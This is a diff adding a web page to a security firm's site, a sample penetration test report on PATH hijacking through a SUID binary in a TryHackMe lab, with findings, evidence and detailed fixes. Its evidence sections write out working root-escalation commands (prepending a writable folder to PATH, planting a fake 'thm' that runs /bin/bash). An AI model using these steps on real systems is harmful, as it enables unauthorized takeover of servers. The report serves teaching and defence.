@@ -1,0 +1,550 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>PATH hijacking penetration test report, R3Security</title>
+  <meta name="description" content="A sample penetration test report on PATH hijacking through a SUID program: a summary for the owner, the proof and the fix.">
+  <link rel="canonical" href="https://securedbyr3.com/reports/program-lookup.html">
+  <meta property="og:site_name" content="R3Security">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Program lookup: a PATH hijacking penetration test report">
+  <meta property="og:description" content="A sample penetration test report on PATH hijacking through a SUID program: a summary for the owner, the proof and the fix.">
+  <meta property="og:url" content="https://securedbyr3.com/reports/program-lookup.html">
+  <meta property="og:image" content="https://securedbyr3.com/img/share-the-way-in.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="A drawing: one line finds the gap in each of three floors and reaches the shop at the bottom.">
+  <meta name="twitter:card" content="summary_large_image">
+  <!-- part: links -->
+  <meta name="theme-color" content="#701420">
+  <link rel="icon" href="/favicon.ico" sizes="32x32">
+  <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+  <link rel="apple-touch-icon" href="/apple-touch-icon.png">
+  <link rel="preload" href="/fonts/plex-sans-semibold.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="preload" href="/fonts/barlow-400.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="stylesheet" href="/css/base.css">
+  <link rel="stylesheet" href="/css/brand.css">
+  <script src="/js/site.js" defer></script>
+  <!-- /part: links -->
+  <script src="/js/pay.js" defer></script>
+  <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Report",
+      "@id": "https://securedbyr3.com/reports/program-lookup.html#report",
+      "headline": "Program lookup: a PATH hijacking penetration test report",
+      "description": "A Linux server where a trusted program can be made to run a fake one, tested and written up in full.",
+      "isAccessibleForFree": true,
+      "author": {
+        "@type": "Person",
+        "@id": "https://securedbyr3.com/about.html#tom",
+        "name": "Tom Griffin",
+        "url": "https://securedbyr3.com/about.html"
+      },
+      "publisher": {
+        "@type": "Organization",
+        "@id": "https://securedbyr3.com/#company",
+        "name": "R3Security",
+        "url": "https://securedbyr3.com/"
+      },
+      "mainEntityOfPage": "https://securedbyr3.com/reports/program-lookup.html"
+    }
+  ]
+}
+  </script>
+</head>
+<body data-name="Program lookup">
+  <!-- part: top -->
+  <a class="skip" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap bar">
+      <a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a>
+      <button class="menu-btn" type="button" aria-expanded="false" aria-controls="site-nav">Menu</button>
+      <nav class="site-nav" id="site-nav" aria-label="Main">
+        <ul>
+          <li><a href="/reports.html">Sample reports</a></li>
+          <li><a href="/test.html">How a test goes</a></li>
+          <li><a href="/blog/">Blog</a></li>
+          <li><a href="/about.html">About</a></li>
+          <li><a href="/contact.html">Contact</a></li>
+          <li><a class="btn btn-primary" href="/request.html">Ask about a test</a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+  <!-- /part: top -->
+  <!-- Written by a script from the report itself. Correct the report, not this page. -->
+  <main id="main">
+    <section class="open-page">
+      <div class="wrap">
+        <p class="kicker">Sample report</p>
+        <h1>Program lookup: a PATH hijacking penetration test report</h1>
+        <p class="lead">A Linux server where a trusted program can be made to run a fake one, tested and written up in full.</p>
+      </div>
+    </section>
+    <section class="band deep">
+      <div class="wrap one-report">
+        <p>A TryHackMe lab, January 2026. 3 weak spots, all marked high.</p>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Program%20lookup%20report" data-window="buy-program-lookup">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <div class="report-text" id="report">
+<section class="page">
+<p class="page-top"><b>R3Security</b><span>Penetration test report</span></p>
+<h2 class="r-h1">Owner&rsquo;s summary</h2>
+<p class="r-system">Practice system: <b>Program lookup (PATH)</b></p>
+<p class="r-lab">A TryHackMe practice lab, a server made to be broken into. Not a customer&rsquo;s system. Tested January 16, 2026.</p>
+<section>
+<h3 class="r-h2">What I found</h3>
+<p>A program that runs with administrator rights called a helper program by its short name only. It sat in a folder that any user could write to. I put my own file there under the helper&rsquo;s name, ran the program, and was administrator. The report lists three weak spots, all marked high, and explains each one:</p>
+<ul class="r-spots">
+<li><span class="r-mark r-high">High</span><span>The two faults below, used together, turn an ordinary user into the administrator.</span></li>
+<li><span class="r-mark r-high">High</span><span>A folder under the users&rsquo; home folders is open for every user to add, change or delete files.</span></li>
+<li><span class="r-mark r-high">High</span><span>A program with administrator rights calls another program by short name instead of its full address.</span></li>
+</ul>
+</section>
+<section>
+<h3 class="r-h2">What it would mean for a business</h3>
+<p>In a real business set up this way, anyone with an ordinary account on the server could take full control of it. They could read every file, including stored passwords and business data, and use the server to attack other computers. This kind of attack is hard to see in the usual logs, and the planted file can stay in place to be used again.</p>
+</section>
+<section>
+<h3 class="r-h2">What to fix first</h3>
+<ol class="r-order">
+<li><b>Right away</b><span>Make the program call its helper by full address. Close the open folder, so only its owner can write to it.</span></li>
+<li><b>Next</b><span>List every program that runs with administrator rights, and take that right away where it isn&rsquo;t needed. Set a safe search list for the whole system.</span></li>
+<li><b>Later</b><span>Watch important folders for changed files, and set alerts. Write the rule down for programmers: full addresses in anything that runs with administrator rights.</span></li>
+</ol>
+</section>
+<p class="page-foot"><span>Tom Griffin, R3Security</span><span>Then the technical report, for whoever does the fixing</span></p>
+</section>
+<section class="page">
+<header class="r-cover">
+<p class="r-kicker">Practice lab report</p>
+<h2 class="r-h1">Security Assessment Report</h2>
+<p class="r-sub">PATH Variable Hijacking - Educational Lab Environment Analysis</p>
+<p class="r-by">Conducted by <strong>R3Security</strong></p>
+<p class="r-by">Cybersecurity Engineer: Tom Griffin</p>
+</header>
+<div class="r-notice">
+<h3 class="r-h2">Important legal disclaimer</h3>
+<h4 class="r-h3">Educational and reference purposes only</h4>
+<p>This penetration test report is based on a controlled lab environment provided by TryHackMe for educational and training purposes. <strong>This is NOT a report of a real production environment.</strong> This document is intended solely as a reference template for organizations whose infrastructure configurations mirror the vulnerabilities identified in this lab scenario.</p>
+<p><strong>R3Security is not affiliated with, endorsed by, or connected to TryHackMe in any capacity.</strong> TryHackMe bears no responsibility for the content, findings, recommendations, or any use of this report. TryHackMe did not commission, review, approve, or participate in the creation of this assessment report.</p>
+<p><strong>Use of This Report:</strong> Recipients should use this report solely as educational reference material. Any implementation of security measures based on this report should be performed by qualified security professionals within your own authorized environment. R3Security assumes no liability for actions taken based on this educational documentation.</p>
+</div>
+<dl class="r-meta">
+<div><dt>Client</dt><dd>Ubuntu Server Environment</dd></div>
+<div><dt>Assessment date</dt><dd>January 16, 2026</dd></div>
+<div><dt>Target system</dt><dd>A TryHackMe lab server</dd></div>
+<div><dt>Assessment type</dt><dd>Educational Lab Analysis - PATH Variable Hijacking</dd></div>
+<div><dt>Tester</dt><dd>Tom Griffin, R3Security</dd></div>
+<div><dt>Report status</dt><dd>Final</dd></div>
+</dl>
+<h3 class="r-h2">Executive Summary</h3>
+<p><strong>Lab Environment Context:</strong> This assessment was conducted within a TryHackMe educational lab environment designed to demonstrate PATH variable hijacking vulnerabilities. The findings documented herein reflect vulnerabilities intentionally configured within this training scenario.</p>
+<p>During my security assessment of this Ubuntu server lab environment, I identified a <strong>HIGH severity privilege escalation vulnerability</strong> that would allow an unprivileged user to gain complete root access through the exploitation of insecure PATH variable configurations and SUID binaries that execute commands without absolute paths in a production environment with similar configurations.</p>
+<p>The vulnerability stems from two critical misconfigurations: First, the directory <strong>/home/murdoch</strong> has world-writable permissions, allowing any user to place executable files within it. Second, a SUID root binary named <strong>test</strong> within this directory executes a command called &ldquo;thm&rdquo; using a relative path rather than an absolute path. By manipulating the PATH environment variable to prioritize the writable directory and creating a malicious executable named &ldquo;thm&rdquo;, an attacker can hijack the execution flow and spawn a root shell when the SUID binary runs.</p>
+<p><strong>If your production environment mirrors this configuration,</strong> immediate action is required to prevent potential system compromise and unauthorized access to protected data. This vulnerability class is particularly dangerous because it can be exploited silently without generating obvious audit logs, and attackers can maintain persistence by leaving malicious executables in place for future exploitation.</p>
+<h3 class="r-h2">Risk Summary</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>#</th><th>Finding</th><th>Severity</th><th class="r-n">CVSS Score</th><th>Status</th></tr></thead>
+<tbody>
+<tr><td>1</td><td>PATH Hijacking via SUID Binary - Privilege Escalation</td><td><span class="r-mark r-high">High</span></td><td>8.4</td><td>Exploited</td></tr>
+<tr><td>2</td><td>World-Writable Directory in User Home Path</td><td><span class="r-mark r-high">High</span></td><td>7.1</td><td>Exploited</td></tr>
+<tr><td>3</td><td>SUID Binary Using Relative Paths</td><td><span class="r-mark r-high">High</span></td><td>7.8</td><td>Exploited</td></tr>
+</tbody>
+</table></div>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #1: PATH Hijacking via SUID Binary Enables Privilege Escalation</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>A critical privilege escalation vulnerability exists due to the combination of a world-writable directory (/home/murdoch) and a SUID root binary (test) that executes commands using relative paths instead of absolute paths. This allows an attacker to manipulate the PATH environment variable, place malicious executables in the writable directory, and hijack the execution flow of the privileged binary to obtain root access.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>The attack leverages Linux&rsquo;s command resolution mechanism. When a program executes a command without specifying its full path (e.g., &ldquo;thm&rdquo; instead of &ldquo;/usr/bin/thm&rdquo;), the system searches through directories listed in the PATH environment variable in order. By prepending a writable directory to PATH and placing a malicious executable with the expected name in that directory, an attacker can force the SUID binary to execute their code with root privileges.</p>
+<p>The SUID binary &ldquo;test&rdquo; has the setuid bit set, meaning it runs with the privileges of its owner (root) rather than the user executing it. When this binary attempts to execute &ldquo;thm&rdquo; without an absolute path, it searches PATH directories and executes the first matching file found—which becomes the attacker&rsquo;s malicious code.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Discovery of Writable Directory</h6>
+<p>Enumeration using find command to locate writable directories accessible to the current user:</p>
+<pre tabindex="0">$ find / -writable 2&gt;/dev/null | awk -F/ '{print $2"/"$3}' | grep -v proc | sort -u
+<span class="r-c"># Output truncated for relevance</span>
+dev/null
+home/murdoch <span class="r-c"># Unusual writable directory in user home path</span>
+run/lock
+tmp/
+var/tmp
+<span class="r-c"># The /home/murdoch directory is writable by the current user (karen)</span>
+<span class="r-c"># This is abnormal as home directories should typically be restrictive</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Analysis of SUID Binary</h6>
+<p>Examination of the /home/murdoch directory revealed a SUID root binary:</p>
+<pre tabindex="0">$ cd /home/murdoch
+$ ls -la
+total 32
+drwxrwxrwx 2 root root 4096 Oct 22 2021 .
+drwxr-xr-x 5 root root 4096 Jun 20 2021 ..
+-rwsr-xr-x 1 root root 16712 Jun 20 2021 test <span class="r-c"># SUID bit set (rws)</span>
+-rw-rw-r-- 1 root root 86 Jun 20 2021 thm.py
+<span class="r-c"># The 's' in rwsr-xr-x indicates SUID bit is set</span>
+<span class="r-c"># This binary runs with root privileges regardless of who executes it</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Binary Behavior Analysis</h6>
+<p>Executing the test binary revealed it attempts to run a command called &ldquo;thm&rdquo;:</p>
+<pre tabindex="0">$ ./test
+sh: 1: thm: not found
+<span class="r-c"># The binary tries to execute "thm" but cannot find it</span>
+<span class="r-c"># Error comes from 'sh' shell, indicating the binary is using a shell command</span>
+<span class="r-c"># Critically: it searches for "thm" not "/usr/bin/thm" or another absolute path</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: PATH Manipulation and Exploitation</h6>
+<p>I manipulated the PATH variable and created a malicious &ldquo;thm&rdquo; executable:</p>
+<pre tabindex="0"><span class="r-c"># Add /home/murdoch to the beginning of PATH</span>
+$ export PATH=/home/murdoch:$PATH
+<span class="r-c"># Create malicious executable that spawns a shell</span>
+$ echo "/bin/bash" &gt; thm
+<span class="r-c"># Make it executable (777 = rwxrwxrwx - full permissions)</span>
+$ chmod 777 thm
+<span class="r-c"># Execute the SUID binary</span>
+$ ./test
+root@ip-10-81-140-18:/home/murdoch# whoami
+root
+<span class="r-c"># Success! I now have a root shell</span>
+<span class="r-c"># The prompt changed from $ to # indicating root privileges</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Flag Retrieval Confirming Root Access</h6>
+<p>With root privileges, I accessed protected files:</p>
+<pre tabindex="0">root@ip-10-81-140-18:/# cd /home/matt
+root@ip-10-81-140-18:/home/matt# ls -lah
+total 12K
+drwxr-xr-x 2 root root 4.0K Jun 20 2021 .
+drwxr-xr-x 5 root root 4.0K Jun 20 2021 ..
+-rwx------ 1 ubuntu ubuntu 14 Jun 20 2021 flag6.txt <span class="r-c"># Only readable by its owner</span>
+root@ip-10-81-140-18:/home/matt# cat flag6.txt
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+<span class="r-c"># Successfully read protected file confirming root privileges</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Understanding the Attack Mechanism</h6>
+<h6 class="r-h6">How PATH Resolution Works:</h6>
+<p>When you type a command like &ldquo;thm&rdquo;, Linux searches for an executable file named &ldquo;thm&rdquo; in each directory listed in your PATH variable, in order from left to right. The first matching file found is executed.</p>
+<p><strong>Normal PATH example:</strong> <code>/usr/local/bin:/usr/bin:/bin</code></p>
+<p><strong>Exploited PATH:</strong> <code>/home/murdoch:/usr/local/bin:/usr/bin:/bin</code></p>
+<p>By prepending /home/murdoch to PATH, I ensure my malicious &ldquo;thm&rdquo; file is found first, before any legitimate system command. When the SUID binary executes &ldquo;thm&rdquo; with root privileges, it runs my malicious code instead of the intended program.</p>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete System Compromise:</strong> Attackers gain immediate root access, bypassing all authentication and authorization controls, enabling complete control over the system.</li>
+<li><strong>Stealth and Persistence:</strong> PATH hijacking attacks are difficult to detect through standard logging mechanisms. Malicious executables can remain in place indefinitely, allowing repeated exploitation.</li>
+<li><strong>Data Breach and Exfiltration:</strong> Root access enables reading of all files including databases, configuration files containing credentials, encryption keys, and sensitive business data.</li>
+<li><strong>Lateral Movement:</strong> Compromised systems serve as launch points for attacks against other infrastructure, potentially compromising the entire network.</li>
+<li><strong>Supply Chain Attacks:</strong> Attackers could modify legitimate binaries or inject malicious code into software build processes, affecting downstream systems and customers.</li>
+<li><strong>Compliance and Legal Risk:</strong> Privilege escalation vulnerabilities represent material weaknesses under frameworks like SOX, PCI-DSS, and HIPAA, potentially resulting in regulatory penalties and legal liability.</li>
+<li><strong>Reputation Damage:</strong> Public disclosure of easily exploitable root access vulnerabilities can severely damage organizational credibility and customer trust.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Use Absolute Paths in SUID Binaries (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Review and modify all SUID binaries to use absolute paths</span>
+<span class="r-c"># Instead of: system("thm")</span>
+<span class="r-c"># Use: system("/usr/local/bin/thm")</span>
+<span class="r-c"># Identify all SUID binaries on the system</span>
+find / -type f -perm -04000 -ls 2&gt;/dev/null
+<span class="r-c"># For custom SUID binaries, review source code and recompile</span>
+<span class="r-c"># Ensure all system() calls, exec() calls use absolute paths</span></pre>
+</li>
+<li><strong>Immediate: Fix Directory Permissions (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Remove world-writable permissions from /home/murdoch</span>
+sudo chmod 755 /home/murdoch
+sudo chown murdoch:murdoch /home/murdoch
+<span class="r-c"># Verify permissions</span>
+ls -ld /home/murdoch
+<span class="r-c"># Should show: drwxr-xr-x (755) not drwxrwxrwx (777)</span>
+<span class="r-c"># Audit all world-writable directories</span>
+find / -type d -perm -0002 -ls 2&gt;/dev/null | grep -v '/proc\|/sys'</pre>
+</li>
+<li><strong>Short-term: Minimize SUID Binary Usage (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Audit all SUID binaries and remove unnecessary ones</span>
+find / -type f -perm -04000 -ls 2&gt;/dev/null &gt; suid_audit.txt
+<span class="r-c"># For each SUID binary, ask:</span>
+<span class="r-c"># 1. Is this necessary?</span>
+<span class="r-c"># 2. Can capabilities be used instead?</span>
+<span class="r-c"># 3. Can sudo with specific commands replace this?</span>
+<span class="r-c"># Remove SUID bit from unnecessary binaries</span>
+sudo chmod u-s /path/to/binary</pre>
+</li>
+<li><strong>Short-term: Implement Secure PATH Environment (P2 - High Priority)</strong>
+<p>Configure system-wide secure PATH settings in /etc/environment and /etc/profile. Ensure PATH only includes trusted directories like /usr/local/sbin, /usr/local/bin, /usr/sbin, /usr/bin, /sbin, /bin. Never include user-writable directories in system PATH. For SUID binaries, explicitly set PATH within the program to a minimal, secure value.</p>
+</li>
+<li><strong>Medium-term: Implement File Integrity Monitoring (P2 - High Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Deploy AIDE or similar FIM solution</span>
+sudo apt install aide
+sudo aideinit
+sudo cp /var/lib/aide/aide.db.new /var/lib/aide/aide.db
+<span class="r-c"># Configure monitoring for critical directories</span>
+<span class="r-c"># Add to /etc/aide/aide.conf:</span>
+/home/murdoch R+b+sha256
+/usr/local/bin R+b+sha256
+/usr/bin R+b+sha256
+<span class="r-c"># Schedule daily integrity checks</span>
+echo "0 2 * * * root /usr/bin/aide --check" &gt;&gt; /etc/crontab</pre>
+</li>
+<li><strong>Medium-term: Enhanced Monitoring and Alerting (P2 - High Priority)</strong>
+<p>Implement auditd rules to monitor execution of SUID binaries and changes to PATH-related environment variables. Configure alerts for suspicious patterns like rapid SUID binary execution, creation of executables in unusual locations, or PATH modifications. Use SIEM solutions to correlate these events with other security indicators.</p>
+</li>
+<li><strong>Long-term: Security Hardening Standards (P3 - Medium Priority)</strong>
+<p>Establish comprehensive secure coding standards requiring absolute paths in all privileged code. Implement automated code review tools to detect relative path usage in SUID/privileged contexts. Conduct quarterly security audits of SUID binaries, file permissions, and PATH configurations. Provide security awareness training to developers on PATH hijacking and privilege escalation risks.</p>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #2: World-Writable Directory in User Home Path</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The directory /home/murdoch has world-writable permissions (777/drwxrwxrwx), allowing any user on the system to create, modify, or delete files within it. This violates security best practices and creates multiple attack vectors including PATH hijacking, file manipulation, and denial of service.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>Unix file permissions are represented by three sets of read (r), write (w), and execute (x) bits for owner, group, and others. The permission string &ldquo;drwxrwxrwx&rdquo; (octal 777) grants full permissions to all users. Home directories should typically be 755 (drwxr-xr-x) or more restrictive, allowing only the owner to write files.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Permission Verification</h6>
+<pre tabindex="0">$ ls -ld /home/murdoch
+drwxrwxrwx 2 root root 4096 Oct 22 2021 /home/murdoch
+<span class="r-c"># ^ ^ ^</span>
+<span class="r-c"># | | |__ Others: rwx (read, write, execute) - DANGEROUS</span>
+<span class="r-c"># | |______ Group: rwx (read, write, execute)</span>
+<span class="r-c"># |__________ Owner: rwx (read, write, execute)</span>
+<span class="r-c"># Any user can create, modify, or delete files in this directory</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Privilege Escalation Enabler:</strong> World-writable directories provide the foundation for PATH hijacking and other privilege escalation attacks.</li>
+<li><strong>Data Integrity:</strong> Attackers can modify or replace legitimate files, potentially causing system instability or data corruption.</li>
+<li><strong>Trojan Deployment:</strong> Malicious executables can be placed in writable directories and renamed to mimic legitimate programs, enabling social engineering attacks.</li>
+<li><strong>Denial of Service:</strong> Attackers can fill world-writable directories with data, exhausting disk space and causing system failures.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Correct Directory Permissions (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Set appropriate permissions on /home/murdoch</span>
+sudo chmod 755 /home/murdoch
+sudo chown murdoch:murdoch /home/murdoch
+<span class="r-c"># Verify the change</span>
+ls -ld /home/murdoch
+<span class="r-c"># Should show: drwxr-xr-x 2 murdoch murdoch</span></pre>
+</li>
+<li><strong>Short-term: System-Wide Permission Audit (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Find all world-writable directories</span>
+find / -type d -perm -0002 ! -path "/proc/*" ! -path "/sys/*" -ls 2&gt;/dev/null
+<span class="r-c"># Legitimate world-writable: /tmp, /var/tmp (with sticky bit)</span>
+<span class="r-c"># Investigate and remediate all others</span></pre>
+</li>
+<li><strong>Short-term: Use a Group for Folders People Share (P2 - High Priority)</strong>
+<pre tabindex="0"><span class="r-c"># When several people need to write to one folder, name them in a group</span>
+sudo groupadd projectteam
+sudo usermod -aG projectteam USERNAME
+sudo mkdir -p /srv/project
+sudo chown root:projectteam /srv/project
+sudo chmod 2770 /srv/project
+<span class="r-c"># Members of the group can write there, everyone else is kept out</span></pre>
+</li>
+<li><strong>Medium-term: Set Safer Defaults for New Accounts (P2 - High Priority)</strong>
+<pre tabindex="0"><span class="r-c"># New home folders closed to other users, in /etc/adduser.conf</span>
+DIR_MODE=0750
+<span class="r-c"># New files closed to other users, in /etc/login.defs</span>
+UMASK 027</pre>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #3: SUID Binary Using Relative Paths</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The program /home/murdoch/test runs with root&rsquo;s rights and starts a second program, thm, by its short name and not by its full address. The system then looks for that name in a list of folders (PATH) that the ordinary user controls. Whoever controls the list decides which program runs as root.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>Findings #1, #2 and #3 are parts of one weakness, and each needs its own fix. Finding #1 is the attack. Finding #2 is the open folder that made it easy. This finding is the cause inside the program itself. If only the folder is closed, the program is still unsafe, because a user can put the folder of their choice first in PATH.</p>
+<p>The error message shows how the program works. It comes from sh, so the program hands the name thm to a shell. The Linux manual for system() warns against using it in a privileged program for this reason: the user&rsquo;s own environment, including PATH, is passed along.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: SUID Permission and Short Program Name</h6>
+<p>The listing shows the SUID bit, and running the program shows that it looks for thm without a folder:</p>
+<pre tabindex="0">$ ls -la /home/murdoch
+-rwsr-xr-x 1 root root 16712 Jun 20 2021 test
+<span class="r-c"># rws = runs with the rights of its owner, root</span>
+$ ./test
+sh: 1: thm: not found
+<span class="r-c"># "thm" and not "/usr/local/bin/thm": the shell searches PATH for it</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete System Compromise:</strong> One mistake in one small program was enough to give an ordinary user full control of the server.</li>
+<li><strong>Hidden Risk in In-House Tools:</strong> Programs written for one job are often installed with high rights and never reviewed again.</li>
+<li><strong>Survives Other Fixes:</strong> Password changes and folder permissions do not repair the program. The weak spot stays until the program is corrected or loses its SUID bit.</li>
+<li><strong>Compliance Risk:</strong> Unreviewed privileged programs conflict with the secure configuration and least privilege requirements of frameworks such as PCI-DSS and CIS Controls.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Take the SUID Bit off This Program (P1 - Critical Priority)</strong>
+<pre tabindex="0">sudo chmod u-s /home/murdoch/test
+<span class="r-c"># Verify: the s is gone</span>
+ls -l /home/murdoch/test
+<span class="r-c"># Should show: -rwxr-xr-x</span></pre>
+</li>
+<li><strong>Immediate: Correct the Program Before It Is Used Again (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c">/* Unsafe: a shell looks for "thm" in the user's own PATH */</span>
+system("thm");
+
+<span class="r-c">/* Safer: full address, no shell, a clean environment */</span>
+char *const args[] = {"/usr/local/bin/thm", NULL};
+char *const env[]  = {"PATH=/usr/bin:/bin", NULL};
+execve("/usr/local/bin/thm", args, env);</pre>
+</li>
+<li><strong>Short-term: Look for the Same Mistake Elsewhere (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># List SUID programs that did not come from an Ubuntu package</span>
+sudo find / -xdev -type f -perm -4000 -exec sh -c \
+  'dpkg -S "$1" &gt;/dev/null 2&gt;&amp;1 || echo "$1"' _ {} \;
+<span class="r-c"># A few normal programs may be listed too, so check each one by hand.</span>
+<span class="r-c"># The text inside a program can show short program names:</span>
+strings /path/to/program</pre>
+</li>
+<li><strong>Medium-term: Replace SUID with a Narrow sudo Rule (P2 - High Priority)</strong>
+<p>When a user needs one task done with root&rsquo;s rights, a sudo rule for that exact command is easier to review and is logged. By default on Ubuntu, sudo also uses its own safe search list (secure_path) and not the user&rsquo;s PATH.</p>
+<pre tabindex="0"><span class="r-c"># Edit with: sudo visudo -f /etc/sudoers.d/thm</span>
+karen ALL=(root) /usr/local/bin/thm</pre>
+</li>
+</ol>
+</section>
+<h3 class="r-h2">Attack Chain Summary</h3>
+<p>The following diagram illustrates how an attacker with basic user access can achieve complete system compromise:</p>
+<pre tabindex="0">[1] Initial Access (Low-Privileged User)
+    ↓
+    User "karen" session on the server
+
+[2] Enumeration Phase
+    ↓
+    Command: find / -writable
+    Discovery: /home/murdoch can be written to by every user (Finding #2)
+    Command: ls -la /home/murdoch
+    Discovery: "test" runs with root's rights (SUID)
+
+[3] Vulnerability Research
+    ↓
+    Command: ./test
+    Result: sh: 1: thm: not found
+    Meaning: the program looks for "thm" by short name (Finding #3)
+
+[4] Exploitation and Privilege Escalation
+    ↓
+    Put /home/murdoch first in PATH
+    Placed a file named "thm" there that opens a shell
+    Ran ./test again (Finding #1)
+    Result: root@ip-10-81-140-18
+
+[5] Post-Exploitation Activities
+    ↓
+    • Retrieved flag: cat /home/matt/flag6.txt → <span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+    • Potential actions: Install backdoors, exfiltrate data, pivot to other systems</pre>
+<div>
+<h3 class="r-h2">Recommendations Priority Matrix</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>Priority</th><th>Action</th><th>Timeline</th><th>Effort</th></tr></thead>
+<tbody>
+<tr><td>P1</td><td>Take the SUID bit off /home/murdoch/test</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Close /home/murdoch to other users (chmod 755 or stricter)</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Correct the program: full address, no shell, clean environment</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P1</td><td>List and review every SUID program and world-writable folder</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Replace SUID programs with narrow sudo rules</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Watch important folders and SUID programs for changes</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+<tr><td>P3</td><td>Make full addresses in privileged code a written rule, checked in review</td><td class="r-n">Long-term (1-3 months)</td><td>Medium</td></tr>
+</tbody>
+</table></div>
+</div>
+<p class="r-signoff"><b>Tom Griffin, R3Security</b> · Assessment date: January 16, 2026 · Write-up completed December 30, 2026</p>
+</section>
+        </div>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Program%20lookup%20report" data-window="buy-program-lookup">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <p><a href="/reports.html">All six sample reports</a></p>
+      </div>
+    </section>
+    <div class="band more">
+      <div class="wrap">
+        <section class="window slim buy" id="buy-program-lookup" data-report="Program lookup">
+          <h2>The PDF: Program lookup</h2>
+          <p>It says what the weak spots are, what they could mean for a business, and what to fix first. A report about your own systems would look like this.</p>
+          <p>A PDF, 12 pages. It is the report you can read here for free, as a file to keep and print. Passwords, keys and lab answers are covered in it too.</p>
+          <div class="buy-place"><p>To get it, <a href="/contact.html?about=Program%20lookup%20report" target="_blank" rel="noopener">write to me</a>.</p></div>
+        </section>
+      </div>
+    </div>
+  </main>
+  <!-- part: foot -->
+  <footer class="site-footer">
+    <div class="wrap">
+      <div class="cols">
+        <div>
+          <p><a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a></p>
+          <p class="muted">Penetration testing for small business. R3Security LLC is a Michigan company, run by me, Tom Griffin.</p>
+        </div>
+        <nav aria-label="Pages">
+          <h2>Pages</h2>
+          <ul>
+            <li><a href="/reports.html">Sample reports</a></li>
+            <li><a href="/test.html">How a test goes</a></li>
+            <li><a href="/blog/">Blog</a></li>
